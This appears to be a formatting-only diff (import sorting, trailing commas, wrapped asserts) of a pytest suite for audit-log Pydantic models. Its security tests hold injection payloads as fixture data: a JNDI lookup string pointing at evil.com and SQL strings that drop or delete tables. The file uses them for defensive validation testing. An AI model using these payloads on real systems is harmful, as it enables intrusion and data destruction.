@@ -15,26 +15,27 @@ Coverage Target: 98%+ with exhaustive field validation
 Version: 2.1.0 - Fixed ObjectId/string handling
 """
 
-import pytest
-import json
-from datetime import datetime, timezone
-from typing import Dict, Any, List, Optional
-from bson import ObjectId
-from pydantic import ValidationError, EmailStr
 import ipaddress
-import time
+import json
 import sys
+import time
+from datetime import datetime, timezone
+from typing import Any, Dict, List, Optional
+
+import pytest
+from bson import ObjectId
+from pydantic import EmailStr, ValidationError
 
 # Import models to test
 from audit_compliance.models.audit_models import AuditAction, AuditLog
-from user_management.models.user_models import UserRole, PyObjectId
-
+from user_management.models.user_models import PyObjectId, UserRole
 
 pytestmark = pytest.mark.unit
 
 # ============================================================================
 # Fixtures
 # ============================================================================
+
 
 @pytest.fixture
 def valid_audit_log_data() -> Dict[str, Any]:
@@ -49,16 +50,14 @@ def valid_audit_log_data() -> Dict[str, Any]:
         "ip_address": "192.168.1.100",
         "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
         "details": {"login_method": "password", "mfa_enabled": True},
-        "status": "success"
+        "status": "success",
     }
 
 
 @pytest.fixture
 def minimal_valid_data() -> Dict[str, Any]:
     """Minimal valid audit log data"""
-    return {
-        "action": AuditAction.USER_LOGIN
-    }
+    return {"action": AuditAction.USER_LOGIN}
 
 
 @pytest.fixture
@@ -70,7 +69,7 @@ def failed_audit_log_data() -> Dict[str, Any]:
         "user_email": "user@example.com",
         "ip_address": "192.168.1.100",
         "status": "failed",
-        "error_message": "Authentication failed: Invalid password"
+        "error_message": "Authentication failed: Invalid password",
     }
 
 
@@ -94,10 +93,10 @@ def comprehensive_audit_log_data() -> Dict[str, Any]:
             "quality_metrics": {
                 "ocr_confidence": 0.95,
                 "layout_detected": True,
-                "tables_found": 2
-            }
+                "tables_found": 2,
+            },
         },
-        "status": "success"
+        "status": "success",
     }
 
 
@@ -105,60 +104,82 @@ def comprehensive_audit_log_data() -> Dict[str, Any]:
 # Test AuditAction Enum
 # ============================================================================
 
+
 class TestAuditActionEnum:
     """Production-grade tests for AuditAction enum"""
 
     def test_audit_action_values_completeness(self):
         """Test all required audit actions are defined"""
         required_actions = [
-            "user:login", "user:logout", "user:register",
-            "user:verify_email", "user:password_reset", "user:delete",
-            "document:upload", "document:process",
-            "document:download", "document:delete",
-            "user:role_change", "user:status_change"
+            "user:login",
+            "user:logout",
+            "user:register",
+            "user:verify_email",
+            "user:password_reset",
+            "user:delete",
+            "document:upload",
+            "document:process",
+            "document:download",
+            "document:delete",
+            "user:role_change",
+            "user:status_change",
         ]
 
         actual_actions = [action.value for action in AuditAction]
 
-        assert len(actual_actions) == len(required_actions), \
-            f"Expected {len(required_actions)} actions, got {len(actual_actions)}"
-        assert set(actual_actions) == set(required_actions), \
-            f"Missing actions: {set(required_actions) - set(actual_actions)}"
+        assert len(actual_actions) == len(
+            required_actions
+        ), f"Expected {len(required_actions)} actions, got {len(actual_actions)}"
+        assert set(actual_actions) == set(
+            required_actions
+        ), f"Missing actions: {set(required_actions) - set(actual_actions)}"
 
     def test_audit_action_categorization(self):
         """Test audit actions are properly categorized"""
         user_actions = [
-            AuditAction.USER_LOGIN, AuditAction.USER_LOGOUT,
-            AuditAction.USER_REGISTER, AuditAction.USER_VERIFY_EMAIL,
-            AuditAction.USER_PASSWORD_RESET, AuditAction.USER_ROLE_CHANGE,
-            AuditAction.USER_STATUS_CHANGE, AuditAction.USER_DELETE
+            AuditAction.USER_LOGIN,
+            AuditAction.USER_LOGOUT,
+            AuditAction.USER_REGISTER,
+            AuditAction.USER_VERIFY_EMAIL,
+            AuditAction.USER_PASSWORD_RESET,
+            AuditAction.USER_ROLE_CHANGE,
+            AuditAction.USER_STATUS_CHANGE,
+            AuditAction.USER_DELETE,
         ]
 
         document_actions = [
-            AuditAction.DOCUMENT_UPLOAD, AuditAction.DOCUMENT_PROCESS,
-            AuditAction.DOCUMENT_DOWNLOAD, AuditAction.DOCUMENT_DELETE
+            AuditAction.DOCUMENT_UPLOAD,
+            AuditAction.DOCUMENT_PROCESS,
+            AuditAction.DOCUMENT_DOWNLOAD,
+            AuditAction.DOCUMENT_DELETE,
         ]
 
         for action in user_actions:
-            assert action.value.startswith("user:"), \
-                f"User action {action} not properly categorized"
+            assert action.value.startswith(
+                "user:"
+            ), f"User action {action} not properly categorized"
 
         for action in document_actions:
-            assert action.value.startswith("document:"), \
-                f"Document action {action} not properly categorized"
+            assert action.value.startswith(
+                "document:"
+            ), f"Document action {action} not properly categorized"
 
     def test_audit_action_naming_convention(self):
         """Test audit actions follow consistent naming convention"""
         for action in AuditAction:
             parts = action.value.split(":")
-            assert len(parts) == 2, \
-                f"Action {action} must follow 'resource:action' format"
+            assert (
+                len(parts) == 2
+            ), f"Action {action} must follow 'resource:action' format"
 
             resource, operation = parts
-            assert resource in ["user", "document"], \
-                f"Resource '{resource}' not allowed (must be 'user' or 'document')"
-            assert operation.replace("_", "").isalpha(), \
-                f"Operation '{operation}' contains invalid characters"
+            assert resource in [
+                "user",
+                "document",
+            ], f"Resource '{resource}' not allowed (must be 'user' or 'document')"
+            assert operation.replace(
+                "_", ""
+            ).isalpha(), f"Operation '{operation}' contains invalid characters"
 
     def test_audit_action_serialization(self):
         """Test audit actions serialize correctly to JSON"""
@@ -166,7 +187,7 @@ class TestAuditActionEnum:
             (AuditAction.USER_LOGIN, "user:login"),
             (AuditAction.DOCUMENT_UPLOAD, "document:upload"),
             (AuditAction.USER_ROLE_CHANGE, "user:role_change"),
-            (AuditAction.USER_DELETE, "user:delete")
+            (AuditAction.USER_DELETE, "user:delete"),
         ]
 
         for action, expected_value in test_cases:
@@ -181,16 +202,15 @@ class TestAuditActionEnum:
     def test_audit_action_case_sensitivity(self):
         """Test audit actions use consistent case"""
         for action in AuditAction:
-            assert action.value.islower(), \
-                f"Action {action} should be lowercase"
-            assert ":" in action.value, \
-                f"Action {action} should contain colon separator"
+            assert action.value.islower(), f"Action {action} should be lowercase"
+            assert (
+                ":" in action.value
+            ), f"Action {action} should contain colon separator"
 
     def test_audit_action_uniqueness(self):
         """Test all audit action values are unique"""
         values = [action.value for action in AuditAction]
-        assert len(values) == len(set(values)), \
-            "Duplicate audit action values found"
+        assert len(values) == len(set(values)), "Duplicate audit action values found"
 
     def test_audit_action_from_string(self):
         """Test creating AuditAction from string value"""
@@ -204,6 +224,7 @@ class TestAuditActionEnum:
 # ============================================================================
 # Test AuditLog Model Creation
 # ============================================================================
+
 
 class TestAuditLogCreation:
     """Comprehensive tests for AuditLog model instantiation"""
@@ -260,15 +281,25 @@ class TestAuditLogCreation:
         audit_ts = audit_log.timestamp
         if audit_ts.tzinfo is not None:
             audit_ts = audit_ts.replace(tzinfo=None)
-        before_ts = before_creation.replace(tzinfo=None) if before_creation.tzinfo else before_creation
-        after_ts = after_creation.replace(tzinfo=None) if after_creation.tzinfo else after_creation
+        before_ts = (
+            before_creation.replace(tzinfo=None)
+            if before_creation.tzinfo
+            else before_creation
+        )
+        after_ts = (
+            after_creation.replace(tzinfo=None)
+            if after_creation.tzinfo
+            else after_creation
+        )
 
-        assert before_ts <= audit_ts <= after_ts, \
-            "Timestamp should be between before and after creation times"
+        assert (
+            before_ts <= audit_ts <= after_ts
+        ), "Timestamp should be between before and after creation times"
 
         time_diff = after_ts - audit_ts
-        assert abs(time_diff.total_seconds()) < 1.0, \
-            f"Timestamp should be current, diff: {time_diff.total_seconds()}s"
+        assert (
+            abs(time_diff.total_seconds()) < 1.0
+        ), f"Timestamp should be current, diff: {time_diff.total_seconds()}s"
 
     def test_audit_log_id_generation(self):
         """Test ID generation using PyObjectId"""
@@ -276,18 +307,20 @@ class TestAuditLogCreation:
 
         # FIXED: The model returns ObjectId, not string
         assert audit_log.id is not None
-        assert isinstance(audit_log.id, ObjectId), \
-            f"Expected ObjectId, got {type(audit_log.id)}"
-        assert isinstance(audit_log.id, PyObjectId), \
-            "ID should be instance of PyObjectId"
+        assert isinstance(
+            audit_log.id, ObjectId
+        ), f"Expected ObjectId, got {type(audit_log.id)}"
+        assert isinstance(
+            audit_log.id, PyObjectId
+        ), "ID should be instance of PyObjectId"
 
         # Verify it's a valid ObjectId (should not raise exception)
-        assert ObjectId.is_valid(str(audit_log.id)), \
-            "ID should be a valid ObjectId string when converted"
+        assert ObjectId.is_valid(
+            str(audit_log.id)
+        ), "ID should be a valid ObjectId string when converted"
 
         # Verify string representation is 24 characters
-        assert len(str(audit_log.id)) == 24, \
-            "ObjectId string should be 24 characters"
+        assert len(str(audit_log.id)) == 24, "ObjectId string should be 24 characters"
 
     def test_audit_log_default_status(self):
         """Test default status is 'success'"""
@@ -299,7 +332,7 @@ class TestAuditLogCreation:
         # Test with dictionary
         audit_log1 = AuditLog(
             action=AuditAction.USER_LOGIN,
-            details={"key": "value", "nested": {"data": 123}}
+            details={"key": "value", "nested": {"data": 123}},
         )
         assert audit_log1.details == {"key": "value", "nested": {"data": 123}}
 
@@ -309,23 +342,19 @@ class TestAuditLogCreation:
 
         # Test with complex nested structure
         complex_details = {
-            "session": {
-                "id": "sess_123",
-                "duration_ms": 1500,
-                "secure": True
-            },
-            "request": {
-                "headers": {"user-agent": "test"},
-                "size_bytes": 1024
-            }
+            "session": {"id": "sess_123", "duration_ms": 1500, "secure": True},
+            "request": {"headers": {"user-agent": "test"}, "size_bytes": 1024},
         }
-        audit_log3 = AuditLog(action=AuditAction.DOCUMENT_UPLOAD, details=complex_details)
+        audit_log3 = AuditLog(
+            action=AuditAction.DOCUMENT_UPLOAD, details=complex_details
+        )
         assert audit_log3.details == complex_details
 
 
 # ============================================================================
 # Test AuditLog Field Validation
 # ============================================================================
+
 
 class TestAuditLogFieldValidation:
     """Production-grade field validation tests"""
@@ -363,7 +392,7 @@ class TestAuditLogFieldValidation:
             "admin_user",
             "test@example.com",
             None,
-            "123"
+            "123",
         ]
 
         for user_id in valid_cases:
@@ -371,14 +400,16 @@ class TestAuditLogFieldValidation:
             assert audit_log.user_id == user_id
 
         # Dynamically detect max length constraint
-        user_id_field = AuditLog.model_fields.get('user_id')
-        max_length = getattr(user_id_field, 'max_length', None)
+        user_id_field = AuditLog.model_fields.get("user_id")
+        max_length = getattr(user_id_field, "max_length", None)
 
         if max_length:
             long_user_id = "a" * (max_length + 1)
             with pytest.raises(ValidationError) as exc_info:
                 AuditLog(action=AuditAction.USER_LOGIN, user_id=long_user_id)
-            assert f"String should have at most {max_length} characters" in str(exc_info.value)
+            assert f"String should have at most {max_length} characters" in str(
+                exc_info.value
+            )
 
     def test_user_email_validation(self):
         """Test user_email field with EmailStr validation"""
@@ -386,7 +417,7 @@ class TestAuditLogFieldValidation:
             "test@example.com",
             "user.name+tag@domain.co.uk",
             "user@sub.domain.com",
-            None
+            None,
         ]
 
         for email in valid_emails:
@@ -412,14 +443,16 @@ class TestAuditLogFieldValidation:
                 AuditLog(action=AuditAction.USER_LOGIN, user_email=email)
 
         # Dynamically detect max length constraint
-        email_field = AuditLog.model_fields.get('user_email')
-        max_length = getattr(email_field, 'max_length', None)
+        email_field = AuditLog.model_fields.get("user_email")
+        max_length = getattr(email_field, "max_length", None)
 
         if max_length:
             long_email = "a" * (max_length + 1) + "@example.com"
             with pytest.raises(ValidationError) as exc_info:
                 AuditLog(action=AuditAction.USER_LOGIN, user_email=long_email)
-            assert f"String should have at most {max_length} characters" in str(exc_info.value)
+            assert f"String should have at most {max_length} characters" in str(
+                exc_info.value
+            )
 
     def test_user_role_validation(self):
         """Test user_role field validation"""
@@ -461,7 +494,7 @@ class TestAuditLogFieldValidation:
             "2001:db8::1",
             "::1",
             None,
-            ""
+            "",
         ]
 
         for ip in valid_ips:
@@ -469,15 +502,17 @@ class TestAuditLogFieldValidation:
             assert audit_log.ip_address == ip
 
         # Dynamically detect if max length constraint exists
-        ip_field = AuditLog.model_fields.get('ip_address')
-        max_length = getattr(ip_field, 'max_length', None)
+        ip_field = AuditLog.model_fields.get("ip_address")
+        max_length = getattr(ip_field, "max_length", None)
 
         if max_length:
             # Test max length constraint if it exists
             long_ip = "a" * (max_length + 1)
             with pytest.raises(ValidationError) as exc_info:
                 AuditLog(action=AuditAction.USER_LOGIN, ip_address=long_ip)
-            assert f"String should have at most {max_length} characters" in str(exc_info.value)
+            assert f"String should have at most {max_length} characters" in str(
+                exc_info.value
+            )
         else:
             # No max length constraint - test that very long IPs are accepted
             very_long_ip = "a" * 1000
@@ -514,7 +549,9 @@ class TestAuditLogFieldValidation:
 
         # Test boundary - exactly max length should work
         exact_length_agent = "A" * max_length
-        audit_log_exact = AuditLog(action=AuditAction.USER_LOGIN, user_agent=exact_length_agent)
+        audit_log_exact = AuditLog(
+            action=AuditAction.USER_LOGIN, user_agent=exact_length_agent
+        )
         assert len(audit_log_exact.user_agent) == max_length
 
         # Test exceeding max length - should raise ValidationError
@@ -522,7 +559,7 @@ class TestAuditLogFieldValidation:
         with pytest.raises(ValidationError) as exc_info:
             AuditLog(action=AuditAction.USER_LOGIN, user_agent=long_agent)
         assert "String should have at most 1024 characters" in str(exc_info.value)
-        assert exc_info.value.errors()[0]['type'] == 'string_too_long'
+        assert exc_info.value.errors()[0]["type"] == "string_too_long"
 
         # None and empty are allowed
         audit_log_none = AuditLog(action=AuditAction.USER_LOGIN, user_agent=None)
@@ -534,18 +571,22 @@ class TestAuditLogFieldValidation:
     def test_resource_id_validation(self):
         """Test resource_id field max length constraint"""
         valid_resource = "doc_123456"
-        audit_log = AuditLog(action=AuditAction.DOCUMENT_UPLOAD, resource_id=valid_resource)
+        audit_log = AuditLog(
+            action=AuditAction.DOCUMENT_UPLOAD, resource_id=valid_resource
+        )
         assert audit_log.resource_id == valid_resource
 
         # Dynamically detect max length constraint
-        resource_id_field = AuditLog.model_fields.get('resource_id')
-        max_length = getattr(resource_id_field, 'max_length', None)
+        resource_id_field = AuditLog.model_fields.get("resource_id")
+        max_length = getattr(resource_id_field, "max_length", None)
 
         if max_length:
             long_resource = "a" * (max_length + 1)
             with pytest.raises(ValidationError) as exc_info:
                 AuditLog(action=AuditAction.DOCUMENT_UPLOAD, resource_id=long_resource)
-            assert f"String should have at most {max_length} characters" in str(exc_info.value)
+            assert f"String should have at most {max_length} characters" in str(
+                exc_info.value
+            )
 
     def test_resource_type_validation(self):
         """Test resource_type field max length constraint"""
@@ -553,34 +594,33 @@ class TestAuditLogFieldValidation:
 
         for resource_type in valid_types:
             audit_log = AuditLog(
-                action=AuditAction.DOCUMENT_UPLOAD,
-                resource_type=resource_type
+                action=AuditAction.DOCUMENT_UPLOAD, resource_type=resource_type
             )
             assert audit_log.resource_type == resource_type
 
         # Dynamically detect max length constraint
-        resource_type_field = AuditLog.model_fields.get('resource_type')
-        max_length = getattr(resource_type_field, 'max_length', None)
+        resource_type_field = AuditLog.model_fields.get("resource_type")
+        max_length = getattr(resource_type_field, "max_length", None)
 
         if max_length:
             long_type = "a" * (max_length + 1)
             with pytest.raises(ValidationError) as exc_info:
                 AuditLog(action=AuditAction.DOCUMENT_UPLOAD, resource_type=long_type)
-            assert f"String should have at most {max_length} characters" in str(exc_info.value)
+            assert f"String should have at most {max_length} characters" in str(
+                exc_info.value
+            )
 
     def test_error_message_validation(self):
         """Test error_message field max length constraint"""
         valid_message = "Authentication failed"
         audit_log = AuditLog(
-            action=AuditAction.USER_LOGIN,
-            status="failed",
-            error_message=valid_message
+            action=AuditAction.USER_LOGIN, status="failed", error_message=valid_message
         )
         assert audit_log.error_message == valid_message
 
         # Dynamically detect max length constraint
-        error_message_field = AuditLog.model_fields.get('error_message')
-        max_length = getattr(error_message_field, 'max_length', None)
+        error_message_field = AuditLog.model_fields.get("error_message")
+        max_length = getattr(error_message_field, "max_length", None)
 
         if max_length:
             long_message = "A" * (max_length + 1)
@@ -588,9 +628,11 @@ class TestAuditLogFieldValidation:
                 AuditLog(
                     action=AuditAction.USER_LOGIN,
                     status="failed",
-                    error_message=long_message
+                    error_message=long_message,
                 )
-            assert f"String should have at most {max_length} characters" in str(exc_info.value)
+            assert f"String should have at most {max_length} characters" in str(
+                exc_info.value
+            )
 
         # Test various valid message types
         valid_messages = [
@@ -598,14 +640,12 @@ class TestAuditLogFieldValidation:
             "",
             "Error: Connection refused",
             "Authentication failed: Invalid credentials",
-            "Permission denied for resource doc_123"
+            "Permission denied for resource doc_123",
         ]
 
         for message in valid_messages:
             audit_log = AuditLog(
-                action=AuditAction.USER_LOGIN,
-                status="failed",
-                error_message=message
+                action=AuditAction.USER_LOGIN, status="failed", error_message=message
             )
             assert audit_log.error_message == message
 
@@ -613,6 +653,7 @@ class TestAuditLogFieldValidation:
 # ============================================================================
 # Test AuditLog Serialization
 # ============================================================================
+
 
 class TestAuditLogSerialization:
     """Production-grade serialization and deserialization tests"""
@@ -627,9 +668,18 @@ class TestAuditLogSerialization:
 
         # Verify all required fields present
         required_fields = [
-            "_id", "action", "timestamp", "status", "user_id",
-            "user_email", "user_role", "resource_id", "resource_type",
-            "ip_address", "user_agent", "details"
+            "_id",
+            "action",
+            "timestamp",
+            "status",
+            "user_id",
+            "user_email",
+            "user_role",
+            "resource_id",
+            "resource_type",
+            "ip_address",
+            "user_agent",
+            "details",
         ]
 
         for field in required_fields:
@@ -681,7 +731,7 @@ class TestAuditLogSerialization:
             "action": "user:login",
             "timestamp": timestamp,
             "details": {"test": True},
-            "status": "success"
+            "status": "success",
         }
 
         audit_log = AuditLog(**dict_data)
@@ -703,7 +753,9 @@ class TestAuditLogSerialization:
         # Dict serialization - keeps ObjectId
         dict_data = audit_log.model_dump(by_alias=True)
         assert isinstance(dict_data["_id"], (ObjectId, PyObjectId, str))
-        assert dict_data["_id"] == original_id or str(dict_data["_id"]) == str(original_id)
+        assert dict_data["_id"] == original_id or str(dict_data["_id"]) == str(
+            original_id
+        )
 
         # JSON serialization - converts to string, use by_alias=True
         json_data = audit_log.model_dump_json(by_alias=True)
@@ -738,13 +790,14 @@ class TestAuditLogSerialization:
 
         # Should be ISO 8601 format
         timestamp_str = parsed_data["timestamp"]
-        parsed_timestamp = datetime.fromisoformat(timestamp_str.replace('Z', '+00:00'))
+        parsed_timestamp = datetime.fromisoformat(timestamp_str.replace("Z", "+00:00"))
         assert isinstance(parsed_timestamp, datetime)
 
 
 # ============================================================================
 # Test AuditLog Security Validation
 # ============================================================================
+
 
 class TestAuditLogSecurityValidation:
     """Production-grade security-focused tests"""
@@ -756,15 +809,12 @@ class TestAuditLogSecurityValidation:
             {"sql": "'; DROP TABLE users; --"},
             {"nested": {"evil": "${jndi:ldap://evil.com/a}"}},
             {"oversized": "A" * 100000},  # Large input
-            {"recursive": {"a": {"b": {"c": {"d": "e"}}}}}
+            {"recursive": {"a": {"b": {"c": {"d": "e"}}}}},
         ]
 
         for malicious_input in malicious_inputs:
             # Should not raise validation errors
-            audit_log = AuditLog(
-                action=AuditAction.USER_LOGIN,
-                details=malicious_input
-            )
+            audit_log = AuditLog(action=AuditAction.USER_LOGIN, details=malicious_input)
 
             # Should store as-is (sanitization is handled at application layer)
             assert audit_log.details == malicious_input
@@ -775,21 +825,17 @@ class TestAuditLogSecurityValidation:
         with pytest.raises(ValidationError):
             AuditLog(
                 action=AuditAction.USER_LOGIN,
-                user_agent="A" * 1025  # Exceeds 1024 limit
+                user_agent="A" * 1025,  # Exceeds 1024 limit
             )
 
         with pytest.raises(ValidationError):
             AuditLog(
-                action=AuditAction.USER_LOGIN,
-                user_id="A" * 101  # Exceeds 100 limit
+                action=AuditAction.USER_LOGIN, user_id="A" * 101  # Exceeds 100 limit
             )
 
         # Details field has no size limit - should be accepted
         large_details = {"large_data": "B" * 1000000}
-        audit_log = AuditLog(
-            action=AuditAction.USER_LOGIN,
-            details=large_details
-        )
+        audit_log = AuditLog(action=AuditAction.USER_LOGIN, details=large_details)
         assert len(audit_log.details["large_data"]) == 1000000
 
     def test_unicode_handling(self):
@@ -799,14 +845,14 @@ class TestAuditLogSecurityValidation:
             "Cyrillic: тест аудит лог",
             "Arabic: سجل التدقيق",
             "Chinese: 审计日志测试",
-            "Special chars: \" ' & < >"
+            "Special chars: \" ' & < >",
         ]
 
         for unicode_input in unicode_inputs:
             audit_log = AuditLog(
                 action=AuditAction.USER_LOGIN,
                 user_agent=unicode_input,
-                details={"unicode_test": unicode_input}
+                details={"unicode_test": unicode_input},
             )
 
             assert audit_log.user_agent == unicode_input
@@ -826,7 +872,7 @@ class TestAuditLogSecurityValidation:
             audit_log = AuditLog(
                 action=AuditAction.USER_LOGIN,
                 user_agent=edge_case,
-                details={"edge_case": edge_case}
+                details={"edge_case": edge_case},
             )
 
             assert audit_log.user_agent == edge_case
@@ -839,7 +885,7 @@ class TestAuditLogSecurityValidation:
             "1; SELECT * FROM users;",
             "' OR '1'='1",
             "admin'--",
-            "'; DELETE FROM audit_logs; --"
+            "'; DELETE FROM audit_logs; --",
         ]
 
         for pattern in sql_injection_patterns:
@@ -848,7 +894,7 @@ class TestAuditLogSecurityValidation:
                 action=AuditAction.USER_LOGIN,
                 user_id=pattern,
                 resource_id=pattern,
-                error_message=pattern
+                error_message=pattern,
             )
 
             assert audit_log.user_id == pattern
@@ -860,6 +906,7 @@ class TestAuditLogSecurityValidation:
 # Test AuditLog Performance
 # ============================================================================
 
+
 class TestAuditLogPerformanceValidation:
     """Production-grade performance and resource usage tests"""
 
@@ -868,7 +915,7 @@ class TestAuditLogPerformanceValidation:
         """Test serialization performance meets requirements"""
         audit_log = AuditLog(
             action=AuditAction.DOCUMENT_PROCESS,
-            details={f"field_{i}": "x" * 100 for i in range(50)}
+            details={f"field_{i}": "x" * 100 for i in range(50)},
         )
 
         start_time = time.perf_counter()
@@ -882,8 +929,9 @@ class TestAuditLogPerformanceValidation:
 
         # Should complete 200 serializations in reasonable time
         operations = iterations * 2
-        assert total_time < 1.0, \
-            f"Serialization too slow: {total_time:.2f}s for {operations} operations"
+        assert (
+            total_time < 1.0
+        ), f"Serialization too slow: {total_time:.2f}s for {operations} operations"
 
     def test_memory_usage_linear_scaling(self):
         """Test memory usage scales linearly with data size"""
@@ -896,10 +944,7 @@ class TestAuditLogPerformanceValidation:
             tracemalloc.start()
 
             details = {"data": "x" * size}
-            audit_log = AuditLog(
-                action=AuditAction.DOCUMENT_PROCESS,
-                details=details
-            )
+            audit_log = AuditLog(action=AuditAction.DOCUMENT_PROCESS, details=details)
 
             json_str = audit_log.model_dump_json()
             current, peak = tracemalloc.get_traced_memory()
@@ -912,15 +957,19 @@ class TestAuditLogPerformanceValidation:
 
         # Verify memory growth is roughly linear
         if len(memory_usage) >= 2:
-            growth_ratio = memory_usage[2] / memory_usage[1] if memory_usage[1] > 0 else 0
+            growth_ratio = (
+                memory_usage[2] / memory_usage[1] if memory_usage[1] > 0 else 0
+            )
             size_ratio = sizes[2] / sizes[1]
-            assert growth_ratio < size_ratio * 2, \
-                f"Memory growth {growth_ratio:.2f}x exceeds linear scaling {size_ratio:.2f}x"
+            assert (
+                growth_ratio < size_ratio * 2
+            ), f"Memory growth {growth_ratio:.2f}x exceeds linear scaling {size_ratio:.2f}x"
 
 
 # ============================================================================
 # Test AuditLog Compliance
 # ============================================================================
+
 
 class TestAuditLogComplianceValidation:
     """Production-grade compliance-focused tests"""
@@ -932,7 +981,7 @@ class TestAuditLogComplianceValidation:
             user_id="user_12345",
             user_email="user.personal@example.com",
             ip_address="192.168.1.100",
-            details={"full_name": "John Doe", "phone": "+1234567890"}
+            details={"full_name": "John Doe", "phone": "+1234567890"},
         )
 
         # These fields are stored as-is - GDPR compliance requires:
@@ -955,39 +1004,35 @@ class TestAuditLogComplianceValidation:
             "action",  # What happened
             "timestamp",  # When it happened
             "user_id",  # Who did it (may be None for system actions)
-            "status"  # Success/failure
+            "status",  # Success/failure
         ]
 
         audit_log = AuditLog(
-            action=AuditAction.USER_LOGIN,
-            user_id="test_user",
-            status="success"
+            action=AuditAction.USER_LOGIN, user_id="test_user", status="success"
         )
 
         dict_data = audit_log.model_dump()
 
         for field in required_fields:
-            assert field in dict_data, \
-                f"Required compliance field '{field}' missing"
+            assert field in dict_data, f"Required compliance field '{field}' missing"
 
     def test_retention_readiness(self):
         """Test model contains fields needed for data retention"""
-        audit_log = AuditLog(
-            action=AuditAction.USER_DELETE,
-            user_id="user_to_delete"
-        )
+        audit_log = AuditLog(action=AuditAction.USER_DELETE, user_id="user_to_delete")
 
-        assert hasattr(audit_log, 'timestamp'), \
-            "Timestamp needed for age-based retention"
-        assert hasattr(audit_log, 'action'), \
-            "Action needed for retention categorization"
+        assert hasattr(
+            audit_log, "timestamp"
+        ), "Timestamp needed for age-based retention"
+        assert hasattr(
+            audit_log, "action"
+        ), "Action needed for retention categorization"
 
         # Verify USER_DELETE action is available
         assert audit_log.action == AuditAction.USER_DELETE.value
 
         dict_data = audit_log.model_dump()
-        assert 'timestamp' in dict_data
-        assert 'action' in dict_data
+        assert "timestamp" in dict_data
+        assert "action" in dict_data
 
         # Note: For production compliance, consider adding:
         # - retention_period: Optional[int] = Field(None, description="Days to retain")
@@ -1000,7 +1045,7 @@ class TestAuditLogComplianceValidation:
         audit_log = AuditLog(
             action=AuditAction.DOCUMENT_DELETE,
             resource_id="doc_123",
-            details={"reason": "user_request"}
+            details={"reason": "user_request"},
         )
 
         # Current model provides basic integrity through:
@@ -1022,7 +1067,7 @@ class TestAuditLogComplianceValidation:
         audit_log = AuditLog(
             action=AuditAction.DOCUMENT_UPLOAD,
             user_id="auditor",
-            resource_id="financial_report_2026_q1.pdf"
+            resource_id="financial_report_2026_q1.pdf",
         )
 
         # SOX requires:
@@ -1041,6 +1086,7 @@ class TestAuditLogComplianceValidation:
 # Test AuditLog Edge Cases
 # ============================================================================
 
+
 class TestAuditLogEdgeCases:
     """Production-grade edge case and boundary testing"""
 
@@ -1054,37 +1100,29 @@ class TestAuditLogEdgeCases:
         ]
 
         for timestamp in extreme_cases:
-            audit_log = AuditLog(
-                action=AuditAction.USER_LOGIN,
-                timestamp=timestamp
-            )
+            audit_log = AuditLog(action=AuditAction.USER_LOGIN, timestamp=timestamp)
             assert audit_log.timestamp == timestamp
 
     def test_boundary_values(self):
         """Test boundary conditions for string fields"""
         # Test maximum allowed lengths
         audit_log_max_user_id = AuditLog(
-            action=AuditAction.USER_LOGIN,
-            user_id="A" * 100
+            action=AuditAction.USER_LOGIN, user_id="A" * 100
         )
         assert len(audit_log_max_user_id.user_id) == 100
 
         audit_log_max_user_agent = AuditLog(
-            action=AuditAction.USER_LOGIN,
-            user_agent="A" * 1024
+            action=AuditAction.USER_LOGIN, user_agent="A" * 1024
         )
         assert len(audit_log_max_user_agent.user_agent) == 1024
 
         audit_log_max_resource_id = AuditLog(
-            action=AuditAction.DOCUMENT_UPLOAD,
-            resource_id="A" * 200
+            action=AuditAction.DOCUMENT_UPLOAD, resource_id="A" * 200
         )
         assert len(audit_log_max_resource_id.resource_id) == 200
 
         audit_log_max_error = AuditLog(
-            action=AuditAction.USER_LOGIN,
-            status="failed",
-            error_message="A" * 1000
+            action=AuditAction.USER_LOGIN, status="failed", error_message="A" * 1000
         )
         assert len(audit_log_max_error.error_message) == 1000
 
@@ -1097,12 +1135,7 @@ class TestAuditLogEdgeCases:
         audit_log = AuditLog(action=AuditAction.USER_LOGIN)
 
         # FIXED: Setting invalid ID should work (direct assignment to id property)
-        invalid_ids = [
-            "",
-            "invalid_objectid",
-            "507f1f77bcf86cd79943901",
-            "x" * 24
-        ]
+        invalid_ids = ["", "invalid_objectid", "507f1f77bcf86cd79943901", "x" * 24]
 
         for invalid_id in invalid_ids:
             audit_log.id = invalid_id
@@ -1130,6 +1163,7 @@ class TestAuditLogEdgeCases:
 # Utility Functions
 # ============================================================================
 
+
 class AuditModelTestUtils:
     """Utility functions for audit model testing"""
 
@@ -1153,10 +1187,10 @@ class AuditModelTestUtils:
                 "quality_metrics": {
                     "ocr_confidence": 0.95,
                     "layout_detected": True,
-                    "tables_found": 2
-                }
+                    "tables_found": 2,
+                },
             },
-            status="success"
+            status="success",
         )
 
     @staticmethod
@@ -1168,7 +1202,7 @@ class AuditModelTestUtils:
             user_email="user@example.com",
             ip_address="192.168.1.100",
             status="failed",
-            error_message="Authentication failed: Invalid password"
+            error_message="Authentication failed: Invalid password",
         )
 
     @staticmethod
@@ -1196,6 +1230,7 @@ class AuditModelTestUtils:
 # ============================================================================
 # Integration Test Examples
 # ============================================================================
+
 
 class TestAuditLogIntegration:
     """Integration-style tests for audit log workflows"""
@@ -1234,7 +1269,7 @@ class TestAuditLogIntegration:
         actions = [
             AuditAction.USER_LOGIN,
             AuditAction.DOCUMENT_UPLOAD,
-            AuditAction.USER_LOGOUT
+            AuditAction.USER_LOGOUT,
         ]
 
         audit_logs = [
